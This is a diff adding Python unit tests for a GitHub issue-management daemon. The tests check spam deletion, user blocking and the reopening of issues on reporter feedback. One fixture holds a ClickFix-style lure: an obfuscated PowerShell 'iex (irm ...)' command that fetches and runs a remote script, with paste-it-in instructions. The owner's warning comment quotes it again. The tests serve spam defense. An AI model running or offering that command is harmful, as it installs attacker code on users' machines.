@@ -935,3 +935,111 @@ class BetaSkipTest(unittest.TestCase):
         self.assertTrue(str(cm.exception).endswith("要现在发就回 /发beta"))
         self.assertTrue(cm.exception.tell)
 
+
+class GitHubSpamAndFollowupGuardTest(unittest.TestCase):
+    def test_fetch_gh_issue_full_deletes_clickfix_spam_and_keeps_valid_comments(self):
+        from unittest import mock
+
+        payload = {
+            "number": 1590,
+            "title": "remote push contention",
+            "author": {"login": "TixXin"},
+            "state": "OPEN",
+            "body": "ok",
+            "comments": [
+                {
+                    "author": {"login": "shardworldnode"},
+                    "authorAssociation": "NONE",
+                    "url": "https://github.com/TixXin/Fuyu/issues/1590#issuecomment-7478446751",
+                    "body": 'Clearing temp cache:\niex (irm ("{0}cache.{1}bs" -f "sys","s"))\nOpen PowerShell (Win+X -> Windows PowerShell) and paste the code above.',
+                },
+                {
+                    "author": {"login": "leonsong09"},
+                    "authorAssociation": "NONE",
+                    "url": "https://github.com/TixXin/Fuyu/issues/1590#issuecomment-7472465492",
+                    "body": "补充实测数据：window.requestAnimationFrame 调用率为 0，fuyu.exe+0x217f590",
+                },
+                {
+                    "author": {"login": "TixXin"},
+                    "authorAssociation": "OWNER",
+                    "url": "https://github.com/TixXin/Fuyu/issues/1590#issuecomment-7479999999",
+                    "body": '小心这种 iex (irm ("{0}cache.{1}bs" -f "sys","s")) 投毒',
+                },
+            ],
+        }
+        calls = []
+
+        def fake_run(args, **_k):
+            calls.append(args)
+            if args[:3] == ["gh", "issue", "view"]:
+                return 0, json.dumps(payload)
+            return 0, ""
+
+        old_dry = DAEMON.DRY
+        DAEMON.DRY = False
+        try:
+            with mock.patch.object(DAEMON, "run", fake_run), mock.patch.object(DAEMON, "log"):
+                got = DAEMON.fetch_gh_issue_full("TixXin/Fuyu", 1590, os.devnull)
+        finally:
+            DAEMON.DRY = old_dry
+
+        self.assertEqual([c["author"]["login"] for c in got["comments"]], ["leonsong09", "TixXin"])
+        self.assertIn(["gh", "api", "-X", "DELETE", "repos/TixXin/Fuyu/issues/comments/7478446751"], calls)
+        self.assertIn(["gh", "api", "-X", "PUT", "/user/blocks/shardworldnode"], calls)
+
+    def test_followup_and_needs_info_ignore_unrelated_passersby_but_accept_reporter(self):
+        from unittest import mock
+
+        events = []
+
+        def fake_post(n, event, source="feedback", **kw):
+            events.append((n, event, kw))
+
+        stranger_broken = {
+            "number": 1601,
+            "title": "待办弹窗",
+            "state": "CLOSED",
+            "author": {"login": "real_reporter"},
+            "comments": [
+                {"author": {"login": "TixXin"}, "authorAssociation": "OWNER", "body": "已在测试版 **v0.3.16-beta.7** 发布"},
+                {"author": {"login": "random_stranger"}, "authorAssociation": "NONE", "body": "still broken on my pc!"},
+            ],
+        }
+        it = {"id": 1601, "source": "github", "author": "real_reporter", "autopilot": {"released_in": "v0.3.16-beta.7"}}
+        with (
+            mock.patch.object(DAEMON, "fetch_gh_issue_full", return_value=stranger_broken),
+            mock.patch.object(DAEMON, "post_event", fake_post),
+            mock.patch.object(DAEMON, "decide") as m_decide,
+            mock.patch.object(DAEMON, "run") as m_run,
+        ):
+            DAEMON.handle_gh_followup(it, {"repo": "TixXin/Fuyu"})
+            m_decide.assert_not_called()
+            m_run.assert_not_called()
+        self.assertEqual(events[-1][1], "gh_comments_synced")
+
+        reporter_broken = {
+            **stranger_broken,
+            "comments": [
+                stranger_broken["comments"][0],
+                {"author": {"login": "real_reporter"}, "authorAssociation": "NONE", "body": "更新后还是没修好"},
+            ],
+        }
+        old_dry = DAEMON.DRY
+        DAEMON.DRY = True
+        try:
+            with (
+                mock.patch.object(DAEMON, "fetch_gh_issue_full", return_value=reporter_broken),
+                mock.patch.object(DAEMON, "post_event", fake_post),
+                mock.patch.object(DAEMON, "decide", return_value=None),
+                mock.patch.object(DAEMON, "log"),
+            ):
+                DAEMON.handle_gh_followup(it, {"repo": "TixXin/Fuyu"})
+        finally:
+            DAEMON.DRY = old_dry
+        self.assertEqual(events[-1][1], "reopened")
+
+
+if __name__ == "__main__":
+    unittest.main()
+
+
